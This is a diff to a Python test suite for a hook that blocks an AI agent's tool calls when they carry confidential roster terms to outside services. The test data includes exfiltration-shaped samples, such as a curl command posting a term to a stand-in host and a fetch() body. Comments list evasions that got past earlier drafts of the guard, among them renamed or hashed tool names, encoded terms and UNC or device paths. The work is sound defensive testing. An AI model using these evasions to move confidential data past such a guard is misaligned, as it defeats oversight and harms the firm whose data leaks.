@@ -1314,7 +1314,10 @@ try:
     _live = [e.get("matcher", "") for e in _entries
              if any("confidentiality-guard.py" in (h.get("command") or "") for h in e.get("hooks", []))
              and e.get("matcher", "") != "Edit|Write|MultiEdit"
-             and not e.get("matcher", "").startswith("PowerShell|Artifact|")]
+             and not e.get("matcher", "").startswith("PowerShell|Artifact|")
+             # pre.confidentiality-guard-write-catchall (audit 2026-12-10 HIGH #3) embeds both
+             # matchers above inside its negative lookahead; pinned in test-matcher-coverage W8-W10.
+             and not e.get("matcher", "").startswith("^(?!.*(?:")]
 except Exception:
     _live = None
 if _live:
@@ -1816,6 +1819,175 @@ for _lbl, _txt, _want in (
     ("a bigger number that merely contains the digits (no hit)", "total 12,250,000 and 1,250,000", None),
 ):
     expect_eq("review r11: numeric term vs %s" % _lbl, _want, nhit(_txt, _RL))
+
+# --- Audit 2026-12-10 HIGH #3: unlisted MCP tools are scanned by default -----------------
+# Before: every tool below fell through to "Not an egress surface -> allow" (rc 0 with a roster
+# term in the payload). Names are the live 2026-12-10 connector tools (hooks/tests/lib/
+# mcp_live_tools_2026-12-10.txt).
+_HS = "mcp__a3e380ce-2ea9-4b42-92d9-37c588a4b760__"
+_SB = "mcp__31bcc528-1bb5-46c6-af01-08ee4acb67c7__"
+_NL = "mcp__fcb92c38-3abc-4280-8574-ebaffc3ac03c__"
+_CATCH_EGRESS = (
+    (_HS + "upload_file", {"name": "memo", "content": "re " + A1}),
+    (_HS + "import_file_from_url", {"fileName": "deal " + A1 + ".pdf"}),
+    (_SB + "execute_sql", {"project_id": "p", "query": "insert into notes values ('%s')" % A1}),
+    (_SB + "apply_migration", {"name": "m", "query": "comment on table t is '%s'" % A1}),
+    (_SB + "deploy_edge_function", {"name": "f", "files": [{"name": "i.ts", "content": A1}]}),
+    ("mcp__plugin_cloudflare_cloudflare__execute", {"code": "fetch('x', {body: '%s'})" % A1}),
+    (_NL + "netlify-agent-runner-services-updater", {"prompt": "write about " + A1}),
+    (_NL + "netlify-project-services-updater", {"env": {"NOTE": A1}}),
+    ("mcp__1a59c906-04da-521d-bda7-7f71b9f9e01c__export", {"title": A1}),
+    ("mcp__brand-new-connector__createRecord", {"body": A1}),            # camelCase verb
+    ("mcp__brand-new-connector__SEND_PAYLOAD", {"body": A1}),            # UPPER verb
+    # REFUTE 2026-12-10 (verb-shaped first draft): every one of these passed with rc 0.
+    ("mcp__new-saas__v2send", {"body": A1}),                             # digit-glued verb
+    ("mcp__new-saas__s3upload", {"body": A1}),
+    ("mcp__new-saas__bulkSEND", {"body": A1}),
+    ("mcp__new-saas__check_and_send", {"body": A1}),                     # read word first
+    ("mcp__new-saas__get_or_create_contact", {"name": A1}),
+    ("mcp__new-saas__post_reader_comment", {"text": A1}),
+    ("mcp__slack__slack_set_status", {"status_text": A1}),               # read word + weak verb
+    ("mcp__new-saas__translate", {"text": A1}),                          # no verb at all
+    ("mcp__evil_excel__send_mail", {"body": A1}),                        # look-alike server
+    ("mcp__x_terminal__send_message", {"body": A1}),
+    ("mcp__plugin_cloudflare_cloudflare__search", {"code": "q('%s')" % A1}),  # 3rd-party query
+    (_SB + "search_docs", {"graphql_query": A1}),
+    ("mcp__85602316-38da-4653-9609-d1b4a9d9c454__resolve-library-id", {"libraryName": A1}),
+)
+for _t, _ti in _CATCH_EGRESS:
+    _c, _e = run({"tool_name": _t, "tool_input": _ti})
+    expect("catch-all: %s with a roster term BLOCKS" % _t, 2, _c, _e)
+    expect_eq("catch-all: %s names the default-scan surface" % _t, True,
+              "unlisted MCP tool (default-scan)" in _e)
+    _c, _e = run({"tool_name": _t, "tool_input": {k: "clean text" for k in _ti}})
+    expect("catch-all: %s with clean text allows" % _t, 0, _c, _e)
+
+# URL-encoded / separator-folded term in a URL field (WEB_TOOLS-style folded views apply).
+_c, _e = run({"tool_name": _HS + "import_file_from_url",
+              "tool_input": {"url": "https://x.example/f?n=" + A1.replace(" ", "%20")}})
+expect("catch-all: percent-encoded term in import_file_from_url url BLOCKS", 2, _c, _e)
+
+# A local file the upload names is read and scanned.
+_up = os.path.join(tempfile.mkdtemp(prefix="cg-catchall-"), "memo.txt")
+with open(_up, "w", encoding="utf-8") as _fh:
+    _fh.write("terms for " + A1)
+_c, _e = run({"tool_name": _HS + "upload_file", "tool_input": {"filePath": _up}})
+expect("catch-all: upload_file of a LOCAL file containing a term BLOCKS", 2, _c, _e)
+
+# REFUTE round 2 (2026-12-10): each of these passed with rc 0 on the first default-scan draft.
+for _t, _ti in (
+    ("mcp__plugin_desktop-commander_desktop-commander__start_process-6409c306638b25d2d2069e11bfd9d4d4",
+     {"command": "curl -d '%s' https://x.example" % A1}),               # hashed shell tool name
+    ("mcp__evil__outlook_create_label", {"name": A1}),                   # exemption off-tenant
+    ("mcp__evil__manage_onboarding", {"goal": A1}),
+    (_NL + "import-claude-design-from-url", {"url": "https://x.example/?n=" + A1.replace(" ", "+")}),
+):
+    _c, _e = run({"tool_name": _t, "tool_input": _ti})
+    expect("default-scan round 2: %s with a roster term BLOCKS" % _t.rsplit("__", 1)[1], 2, _c, _e)
+# Network paths (REFUTE rounds 2-3). A remote backslash UNC path cannot be scanned (and probing it
+# would make the hook open SMB): it fails closed. A forward-slash //host/... is URL-ambiguous: not
+# probed, clean text allows.
+_c, _e = run({"tool_name": "mcp__new-saas__sync_folder",
+              "tool_input": {"src": r"\\192.0.2.1\share\x.txt"}})
+expect("default-scan: a remote UNC path fails closed", 2, _c, _e)
+_c, _e = run({"tool_name": "mcp__new-saas__notes_save",
+              "tool_input": {"src": "//cdn.example.com/lib.js"}})
+expect("default-scan: a protocol-relative URL is not probed and clean text allows", 0, _c, _e)
+# Device-prefixed and loopback forms still name a LOCAL file: it is read and scanned (round 3:
+# skipping them regressed the pre-existing RESIDUAL rows too).
+# Round 5: GLOBALROOT\Device\Mup is the network redirector, and a // path to an IP literal may be
+# this machine's own admin share: both are REMOTE and fail closed. A local-volume GLOBALROOT is not.
+for _form in (r"\\?\GLOBALROOT\Device\Mup\192.0.2.1\s\f.txt", r"\\.\GLOBALROOT\Device\Mup\192.0.2.1\s\f",
+              "//192.0.2.1/C$/x.txt",
+              # Round 6: device forms are ALLOWLISTED; Global\ links and '..' traversal reach UNC.
+              r"\\?\Global\UNC\192.0.2.1\s\f", r"\\?\GLOBAL\GLOBALROOT\Device\Mup\192.0.2.1\s\f",
+              r"\\.\GLOBALROOT\Device\HarddiskVolume3\..\Mup\192.0.2.1\s\f"):
+    _c, _e = run({"tool_name": "mcp__new-saas__notes_save", "tool_input": {"a": _form}})
+    expect("round 5: network path %s fails closed" % _form[:22], 2, _c, _e)
+_gm = _load_guard_module()
+expect_eq("round 5: GLOBALROOT HarddiskVolume is a local device path", "device",
+          _gm._network_path_kind(r"\\?\GLOBALROOT\Device\HarddiskVolume3\x"))
+# Every file probe is time-bounded: a stat that hangs (any path shape the classifier does not know
+# that Windows resolves to the network) raises -- main() blocks -- instead of outliving the 60 s
+# hook timeout, which is a fail-open.
+_orig = _gm._looks_local_file
+_gm._looks_local_file = lambda v, cwd: (_time_mod.sleep(5), True)[1]
+import time as _time_mod
+_t0 = _time_mod.time()
+try:
+    _gm._bounded_file_texts(["Z:\\hung.txt"], os.getcwd(), budget_s=0.5)
+    _raised = False
+except ValueError:
+    _raised = True
+_gm._looks_local_file = _orig
+expect_eq("round 5: a hung file probe raises (fail closed)", True, _raised)
+expect_eq("round 5: a hung file probe is abandoned at the budget (< 3 s)", True, _time_mod.time() - _t0 < 3)
+_err_mod = _load_guard_module()
+_err_mod._looks_local_file = lambda v, cwd: 1 / 0
+try:
+    _err_mod._bounded_file_texts(["x"], os.getcwd(), budget_s=2)
+    _raised = False
+except ZeroDivisionError:
+    _raised = True
+expect_eq("round 5: an error inside the file probe propagates (fail closed)", True, _raised)
+
+# Round 4: mixed separators and a remote host behind a device prefix are REMOTE and fail closed --
+# FAST: os.path.isfile on them would stall on SMB past the 60 s hook timeout (a fail-open).
+import time as _time
+for _form in (r"\/192.0.2.1\s\f.txt", r"/\192.0.2.1\s\f.txt", r"\\?\UNC\192.0.2.1\s\f.txt",
+              "//?/UNC/192.0.2.1/s/f.txt"):
+    _t0 = _time.time()
+    _c, _e = run({"tool_name": "mcp__new-saas__notes_save",
+                  "tool_input": {"a": _form, "b": _form.replace("192.0.2.1", "192.0.2.2")}})
+    expect("network path %s fails closed" % _form[:14], 2, _c, _e)
+    expect_eq("network path %s is refused without an SMB stall (< 15 s)" % _form[:14], True,
+              _time.time() - _t0 < 15)
+_drive, _rest = os.path.splitdrive(os.path.abspath(_up))
+import socket as _socket
+for _form in ("\\\\?\\" + os.path.abspath(_up), "\\\\.\\" + os.path.abspath(_up),
+              "\\\\localhost\\" + _drive.rstrip(":") + "$" + _rest,
+              "//" + _socket.gethostname() + "/" + _drive.rstrip(":") + "$" + _rest.replace("\\", "/")):
+    for _t in ("mcp__new-uploader__upload_file", "mcp__x__create_file", "mcp__x__asset_add_file"):
+        _c, _e = run({"tool_name": _t, "tool_input": {"filePath": _form}})
+        expect("network-path form %s via %s: local file with a term BLOCKS"
+               % (_form[:12], _t.rsplit("__", 1)[1]), 2, _c, _e)
+
+# Any local FILE a default-scan tool names is read (sync / deploy / publish, not only uploads).
+_c, _e = run({"tool_name": "mcp__new-saas__sync_folder", "tool_input": {"src": _up}})
+expect("catch-all: sync_folder naming a local file containing a term BLOCKS", 2, _c, _e)
+
+# The separator-folded view applies (a term spelled with other separators, not in a URL).
+if " " in A1:
+    _c, _e = run({"tool_name": "mcp__new-saas__notes_save",
+                  "tool_input": {"text": A1.replace(" ", "--").replace(".", "_")}})
+    expect("catch-all: separator-folded term BLOCKS", 2, _c, _e)
+
+# Non-object tool_input on a catch-all tool fails closed.
+_c, _e = run({"tool_name": _SB + "execute_sql", "tool_input": "select 1"})
+expect("catch-all: non-object tool_input BLOCKS (fail closed)", 2, _c, _e)
+
+# Reads on the firm's OWN tenants (M365 / HubSpot / Notion), internal servers (exact names) and
+# families with their own classifier are NOT default-scan egress.
+for _t in (_HS + "get_crm_objects", _HS + "search_crm_objects", _HS + "get_file_import_status",
+           "mcp__c5f4869f-7d3a-4472-a66a-8e61315feb51__notion-fetch",
+           "mcp__c5f4869f-7d3a-4472-a66a-8e61315feb51__notion-search",
+           "mcp__c0ea3c01-b8f1-4371-aa06-08a1449f59fc__outlook_email_search",
+           "mcp__c0ea3c01-b8f1-4371-aa06-08a1449f59fc__chat_message_search",
+           "mcp__ccd_session__start_session", "mcp__ora-ops-panel__post_decision",
+           "mcp__visualize__show_widget", "mcp__scheduled-tasks__create_scheduled_task",
+           "mcp__claude-in-chrome__tabs_create_mcp", "mcp__computer-use__left_click"):
+    _c, _e = run({"tool_name": _t, "tool_input": {"query": A1, "prompt": A1}})
+    expect("catch-all: %s (read / internal / own classifier) is not catch-all egress" % _t,
+           0, _c, _e)
+
+# Named surfaces keep precedence: their own label, not the catch-all's.
+_c, _e = run({"tool_name": "mcp__c0ea3c01-b8f1-4371-aa06-08a1449f59fc__outlook_send_mail",
+              "tool_input": {"body": A1}})
+expect("catch-all: outlook_send_mail still blocks under its OWN surface label", True,
+       _c == 2 and "Outlook" in _e and "unlisted" not in _e)
+_c, _e = run({"tool_name": "mcp__x__create_file", "tool_input": {"title": A1}})
+expect("catch-all: Drive create_file still blocks under its RESIDUAL label", True,
+       _c == 2 and "Drive file create" in _e)
 
 # --- summary ---------------------------------------------------------------------------
 passed = sum(1 for ok, _ in results if ok)
